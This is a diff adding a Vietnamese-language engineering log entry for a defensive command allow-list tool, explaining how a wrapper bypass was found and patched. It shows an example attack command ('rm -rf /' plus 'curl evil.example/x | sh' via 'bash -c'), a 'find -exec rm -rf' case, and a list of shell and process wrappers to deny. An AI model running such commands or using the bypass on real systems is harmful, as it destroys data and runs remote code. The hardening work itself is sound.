@@ -807,3 +807,44 @@ Test: 11 test thuần (`tests/test_capability_ledger.py`, không cần Docker) +
 IDOR trên samples/vuln_shop qua `cross_identity_read`; đóng một năng lực rồi tiêu thụ nó ở cả hai chế độ
 shadow/strict) + 1 test markdown. Suite đầy đủ xanh: 1336 passed/1 skipped (nhanh) + Docker đầy đủ (xem
 docs/changelog.md). Chưa đo được gì (chưa chạy với model thật) — giống mọi port trước trong đợt này.
+
+## 28. `intercept/argv_compound.go` — không port nguyên văn, nhưng tìm ra và vá một lỗ hổng thật trong `argv_rules.py`, 2026-11-29
+
+Người dùng xác nhận tiếp tục ("làm hết đi") sau khi xem tóm tắt vòng 7, trong đó `argv_compound.go` (1156
+dòng) là ứng viên DUY NHẤT còn lại. Đọc kỹ toàn bộ file trước khi quyết định port thế nào — không port nguyên
+văn 1156 dòng, vì lý do kiến trúc rõ ràng, không phải ngại việc: `argv_compound.go` tồn tại để phục vụ mô hình
+chính sách CHO PHÉP MẶC ĐỊNH của ARTEX (allow trừ khi một luật deny/ask khớp, kể cả khi lệnh nguy hiểm bị CHÔN
+bên trong một wrapper như `bash -c`/`env`/`find -exec`) — nó PHẢI "nhìn xuyên" wrapper để bắt được thứ lẽ ra bị
+bỏ lọt. `--shell-allow` của secai thì NGƯỢC LẠI: mặc định CHẶN, chỉ cho qua khi khớp CHÍNH XÁC một prefix đơn
+giản, mọi hình dạng khác bị từ chối thẳng — mô hình này KHÔNG CẦN bộ máy AST-walking để an toàn.
+
+Nhưng đọc kỹ phát hiện `argv_rules.py` (đã port tuần trước) vẫn có MỘT LỖ HỔNG THẬT: `_WRAPPERS` (danh sách
+chương trình bị từ chối thẳng vì "chạy argv của chính nó như một lệnh khác") chỉ có 5 tên
+(`command`/`builtin`/`env`/`exec`/`eval`) — thiếu `bash`/`sh`/`zsh`/... và một loạt tiện ích process-control
+(`sudo`, `timeout`, `nice`, `flock`, `xargs`, ...). Hậu quả cụ thể: `--shell-allow '["bash"]'` (một entry hoàn
+toàn hợp lý — người dùng muốn cho agent chạy script một dòng) sẽ khớp
+`bash -c "rm -rf /; curl evil.example/x | sh"` vì `argv_prefix()` chỉ nhìn tới `["bash"]` (arity 1, "bash"
+không có trong bảng ARGV_ARITY) — TOÀN BỘ payload chạy qua, không bị kiểm tra gì thêm. Cùng lỗ hổng xảy ra với
+`find -exec`: `find /tmp -exec rm -rf /important \;` không cần `{}` và không có ký tự metachar nào cả, nên
+không bị chặn bởi scan metachar sẵn có — nếu `find` được allow-list (đã có sẵn trong ARGV_ARITY mặc định vì là
+công cụ recon hữu ích), lệnh `rm -rf` thật sự chạy.
+
+**Cách vá, KHÔNG phải port cơ chế của ARTEX:** ARTEX giải quyết bằng cách unwrap rồi kiểm tra LẠI lệnh bên
+trong theo CÙNG một luật — nhưng secai không có "luật bên trong" nào để kiểm lại trong một allow-list phẳng.
+Cách đúng với kiến trúc secai là: mở rộng `_WRAPPERS` để từ chối THẲNG toàn bộ các chương trình ARTEX's
+`wrapperSpecs`/`isShellWrapper` công nhận là "chạy lệnh được bọc qua argv hoặc chuỗi `-c`/`-S`" — đúng cách đối
+xử mà 5 tên cũ đã có, không phải unwrap-rồi-cho-qua-có-điều-kiện. `find` thì KHÔNG đưa vào `_WRAPPERS` (vẫn
+allow-list được bình thường) — chỉ riêng 4 flag `-exec`/`-execdir`/`-ok`/`-okdir` bị chặn, giống cách
+`findExecMatches` của ARTEX cũng tách `find` ra xử lý riêng thay vì gộp vào `wrapperSpecs` chung.
+
+24 chương trình mới vào `_WRAPPERS`: `sh`/`bash`/`zsh`/`dash`/`ksh`/`fish` (shell -c), `sudo`/`doas` (nâng
+quyền), `timeout`/`nice`/`nohup`/`ionice`/`taskset`/`chrt`/`setsid`/`stdbuf`/`watch` (process-control),
+`flock`/`parallel`/`xargs`/`strace`/`ltrace`/`chroot`/`busybox` (argv relay khác). 33 test mới
+(`tests/test_argv_rules.py`): từ chối cả 24 chương trình mới, test hồi quy cụ thể xác nhận
+`bash -c "rm -rf /..."` không còn khớp `["bash"]` nữa (lỗ hổng được đóng), 5 ca `find -exec` family bị chặn, 3
+ca `find` thường (không `-exec`) vẫn chạy bình thường. Suite đầy đủ xanh (xem docs/changelog.md).
+
+**Bài học phương pháp:** "làm hết đi" không có nghĩa là chép nguyên văn mọi dòng code — phần giá trị thật của
+`argv_compound.go` không nằm ở bộ máy AST-walking (không khớp kiến trúc secai), mà ở DANH SÁCH chương trình nó
+đã xác định là nguy hiểm khi dùng làm wrapper. Tách đúng "ý tưởng cốt lõi" khỏi "cơ chế cụ thể" rồi áp đúng
+cơ chế vào kiến trúc đích là cách port đúng, không phải dịch tay 1156 dòng cho một mô hình chính sách khác hẳn.
